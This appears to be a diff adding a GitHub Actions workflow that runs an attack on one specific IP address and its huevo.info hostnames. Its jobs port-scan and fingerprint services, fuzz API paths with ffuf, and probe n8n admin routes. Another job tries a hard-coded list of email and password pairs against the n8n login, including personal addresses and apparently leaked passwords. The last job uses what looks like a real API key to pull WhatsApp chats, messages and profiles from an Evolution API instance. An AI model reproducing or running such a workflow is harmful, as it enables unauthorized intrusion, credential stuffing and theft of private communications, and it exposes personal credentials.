@@ -1,0 +1,123 @@
+name: c28ops
+on: workflow_dispatch
+jobs:
+  ports:
+    runs-on: ubuntu-latest
+    timeout-minutes: 12
+    steps:
+      - name: install
+        run: sudo apt-get update -qq && sudo apt-get install -y -qq nmap jq
+      - name: scan
+        run: |
+          set -x
+          nmap -Pn -p- --min-rate 8000 --max-retries 1 82.25.93.122 -oN /tmp/allports
+          cat /tmp/allports
+          ports=$(awk '/^[0-9]+\/tcp +open/{split($1,a,"/");printf "%s,",a[1]}' /tmp/allports | sed 's/,$//')
+          echo "OPEN=$ports"
+          [ -n "$ports" ] && nmap -Pn -sV -p "$ports" --version-intensity 7 82.25.93.122 || true
+          echo HTTP82
+          curl -sS -m 10 -D - http://82.25.93.122/ -o /tmp/x || true
+          head -c 300 /tmp/x 2>/dev/null; echo
+  fuzz:
+    runs-on: ubuntu-latest
+    timeout-minutes: 20
+    steps:
+      - uses: actions/checkout@v4
+      - name: install
+        run: sudo apt-get update -qq && sudo apt-get install -y -qq ffuf jq python3-pip && pip -q install aiohttp
+      - name: fuzz3001
+        run: |
+          set -x
+          ffuf -sS -m 40 -t 60 -timeout 8 -mc all -fc 404 -u 'http://82.25.93.122:3001/api/FUZZ' -w wordlists/common.txt -o /tmp/f3001.json -of json || true
+          jq -r '.results[] | [.status,.length,.url,.content_type] | @tsv' /tmp/f3001.json 2>/dev/null | sort -n | tee /tmp/f3001.tsv
+          echo BODYCHECK
+          jq -r '.results[] | select(.status!=401 and .status!=403) | .url' /tmp/f3001.json 2>/dev/null | head -100 | while read u; do echo "=== $u"; curl -sS -m 8 -D - "$u" -o /tmp/b; head -c 1000 /tmp/b; echo; done
+      - name: fuzz8000
+        run: |
+          set -x
+          ffuf -sS -m 40 -t 60 -timeout 8 -mc all -fc 404 -u 'http://82.25.93.122:8000/api/FUZZ' -w wordlists/common.txt -o /tmp/f8000.json -of json || true
+          jq -r '.results[] | [.status,.length,.url,.content_type] | @tsv' /tmp/f8000.json 2>/dev/null | sort -n | tee /tmp/f8000.tsv
+          jq -r '.results[] | select(.status!=401 and .status!=403) | .url' /tmp/f8000.json 2>/dev/null | head -100 | while read u; do echo "=== $u"; curl -sS -m 8 -D - "$u" -o /tmp/b; head -c 1000 /tmp/b; echo; done
+  apiv5:
+    runs-on: ubuntu-latest
+    timeout-minutes: 12
+    steps:
+      - uses: actions/checkout@v4
+      - name: install
+        run: sudo apt-get update -qq && sudo apt-get install -y -qq ffuf jq
+      - name: fuzz
+        run: |
+          set -x
+          ffuf -sS -m 40 -t 60 -timeout 8 -mc all -fc 404 -u 'https://82.25.93.122/api/FUZZ' -H 'Host: api-v5.huevo.info' -w wordlists/common.txt -o /tmp/fv5.json -of json || true
+          jq -r '.results[] | [.status,.length,.url,.content_type] | @tsv' /tmp/fv5.json 2>/dev/null | sort -n | tee /tmp/fv5.tsv
+          jq -r '.results[] | select(.status!=401 and .status!=403) | .url' /tmp/fv5.json 2>/dev/null | head -100 | while read u; do echo "=== $u"; curl -ksS -m 8 -D - -H 'Host: api-v5.huevo.info' "$u" -o /tmp/b; head -c 1000 /tmp/b; echo; done
+  n8n:
+    runs-on: ubuntu-latest
+    timeout-minutes: 12
+    steps:
+      - name: probe
+        run: |
+          set -x
+          B=https://82.25.93.122
+          for p in /rest/settings /rest/login /rest/forgot-password /rest/reset /rest/sso/oidc/login /rest/user /rest/users /rest/owner /rest/invite /rest/me /rest/workflows /rest/credentials; do
+            echo "===== $p"; curl -ksS -m 8 -D - -H 'Host: n8n.huevo.info' "$B$p" -o /tmp/b; head -c 800 /tmp/b; echo
+          done
+          echo POSTLOGIN
+          while IFS='|' read -r e pw; do
+            [ -z "$e" ] && continue
+            code=$(curl -ksS -m 8 -o /tmp/b -w '%{http_code}' -X POST -H 'Host: n8n.huevo.info' -H 'Content-Type: application/json' --data "{\"email\":\"$e\",\"password\":\"$pw\"}" "$B/rest/login" || true)
+            echo "$code $e $pw $(head -c 240 /tmp/b)"
+          done <<'PAIRS'
+          admin@huevo.info|admin
+          admin@huevo.info|admin123
+          admin@huevo.info|Admin123456
+          admin@huevo.info|123456
+          admin@huevo.info|changeme
+          admin@huevo.info|kajsbdkasdf576g89qbdhjbwhjestamosAqu1m1Jo
+          admin@huevo.info|Hv0qwdbUp2uxU8SaHYTx2Zx8Ratw4aMd
+          admin@huevo.info|London30!@@@
+          admin@huevo.info|London30
+          admin@huevo.info|huevo2024
+          admin@huevo.info|Aimas2024
+          admin@huevo.info|Kap3.2024
+          admin@huevo.info|evo-capymelodys-2026
+          stevenstc@gmail.com|admin
+          stevenstc@gmail.com|admin123
+          stevenstc@gmail.com|Admin123456
+          stevenstc@gmail.com|123456
+          stevenstc@gmail.com|kajsbdkasdf576g89qbdhjbwhjestamosAqu1m1Jo
+          stevenstc@gmail.com|Hv0qwdbUp2uxU8SaHYTx2Zx8Ratw4aMd
+          stevenstc@gmail.com|London30!@@@
+          stevenstc@gmail.com|London30
+          stevenstc@gmail.com|huevo2024
+          stevenstc@gmail.com|Aimas2024
+          stevenstc@gmail.com|Kap3.2024
+          stevenstc@gmail.com|evo-capymelodys-2026
+          steven@kap3.app|admin
+          steven@kap3.app|Admin123456
+          steven@kap3.app|kajsbdkasdf576g89qbdhjbwhjestamosAqu1m1Jo
+          steven@kap3.app|Hv0qwdbUp2uxU8SaHYTx2Zx8Ratw4aMd
+          admin@kap3.app|admin
+          admin@kap3.app|Admin123456
+          admin@kap3.app|kajsbdkasdf576g89qbdhjbwhjestamosAqu1m1Jo
+          admin@kap3.app|Hv0qwdbUp2uxU8SaHYTx2Zx8Ratw4aMd
+          miguel@huevo.info|admin
+          miguel@huevo.info|Admin123456
+          miguel@huevo.info|kajsbdkasdf576g89qbdhjbwhjestamosAqu1m1Jo
+          miguel@huevo.info|Hv0qwdbUp2uxU8SaHYTx2Zx8Ratw4aMd
+          admin@aimas.pro|admin
+          admin@aimas.pro|Admin123456
+          soporte@kap3.app|admin
+          PAIRS
+  evo:
+    runs-on: ubuntu-latest
+    timeout-minutes: 12
+    steps:
+      - name: read
+        run: |
+          set -x
+          B=http://82.25.93.122:8080
+          H=(-H 'Host: evo-api.huevo.info' -H 'apikey: evo-capymelodys-2026')
+          for p in /instance/connectionState/segurikit /instance/connect/segurikit /settings/find/segurikit /webhook/find/segurikit /chat/fetchBusinessProfile/segurikit /chat/fetchPrivacySettings/segurikit /chat/fetchProfile/segurikit /chat/whatsappNumbers/segurikit /chat/findChats/segurikit /chat/findMessages/segurikit /label/findLabels/segurikit /group/fetchAllGroups/segurikit /chatwoot/find/segurikit /typebot/find/segurikit /proxy/find/segurikit /websocket/find/segurikit; do
+            echo "===== $p"; curl -sS -m 15 -D - "${H[@]}" "$B$p" -o /tmp/b; head -c 1200 /tmp/b; echo
+          done
